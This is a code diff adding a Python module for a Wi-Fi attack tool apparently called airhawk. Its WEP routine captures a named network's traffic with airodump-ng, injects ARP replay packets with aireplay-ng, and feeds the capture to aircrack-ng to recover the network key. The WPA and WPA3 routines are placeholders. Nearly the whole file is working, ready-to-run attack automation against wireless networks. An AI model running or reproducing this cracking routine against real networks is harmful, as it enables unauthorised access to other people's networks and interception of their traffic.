@@ -1,0 +1,80 @@
+import datetime
+import subprocess
+import threading
+import time
+from pathlib import Path
+
+from airhawk.schemas import NotifyFunc
+
+
+class Sniffing_protocols:
+    capture: subprocess.Popen[bytes] | None = None
+    arp_replay: subprocess.Popen[bytes] | None = None
+    aircrack: subprocess.Popen[bytes] | None = None
+
+    def __init__(self, prefix: Path, notify: NotifyFunc):
+
+        (prefix / "packets").mkdir(
+            parents=True, exist_ok=True
+        )  # Create folder if dont exist
+        self.prefix = prefix / "packets"
+        self.notify = notify
+
+    def _get_current_time(self) -> str:
+        return "_".join(str(datetime.datetime.now()).split())[:-7]
+
+    def _find_captured_file(self, since: float):
+        for _, _, files in self.prefix.walk():
+            if len(files) == 0:
+                return
+            latest_file = self.prefix / files.pop()
+            if latest_file.stat().st_mtime < since:
+                return None
+            return latest_file
+
+    def WEP(self, iface: str, bssid: str, channel: str):
+        thread = threading.Thread(
+            target=self._wep_worker, args=[iface, bssid, channel], daemon=True
+        )
+        thread.start()
+
+    def _wep_worker(self, iface: str, bssid: str, channel: str):
+        since = time.time() - 1
+        deadline = time.time() + 10
+        capture_prefix = str(self.prefix / ("WEP_" + self._get_current_time()))
+        self.capture = subprocess.Popen(
+            [
+                "airodump-ng",
+                "--bssid",
+                bssid,
+                "--channel",
+                channel,
+                "--write",
+                capture_prefix,
+                iface,
+            ]
+        )
+        self.arp_replay = subprocess.Popen(
+            ["aireplay-ng", "--arpreplay", "-b", bssid, iface]
+        )
+        file: Path | None = None
+        while time.time() < deadline:
+            file = self._find_captured_file(since)
+            if file:
+                break
+            time.sleep(2)
+        if not file:
+            self.notify(message="Cannot find capture file", severity="error")
+            return
+        self.aircrack = subprocess.Popen(["aircrack-ng", str(file)])
+
+    def WPA(self):
+        self.notify("WPA1 and WPA2 is not implemented yet", severity="error")
+
+    def WPA3(self):
+        self.notify("WPA3 is not implemented yet", severity="error")
+
+    def stop(self):
+        for proc in [self.capture, self.arp_replay, self.aircrack]:
+            if proc and proc.poll() is None:
+                proc.terminate()
